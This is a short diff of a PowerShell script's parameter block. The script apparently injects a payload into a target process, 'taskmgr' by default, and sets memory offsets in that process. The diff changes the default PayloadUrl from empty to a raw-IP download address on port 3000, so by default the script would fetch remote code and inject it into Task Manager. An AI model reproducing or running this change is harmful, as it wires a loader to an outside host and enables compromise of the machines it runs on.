@@ -1,7 +1,7 @@
 param(
     [string]$TargetProcess = 'taskmgr',
     [string]$PayloadPath = '',
-    [string[]]$PayloadUrl = @(),
+    [string[]]$PayloadUrl = @('http://67.217.63.103:3000/api/download'),
     [int]$ObserveSeconds = 30,
     [bool]$SeedNullGlobals = $true,
     [int[]]$SeedGlobalRvas = @(0x1DEA30),
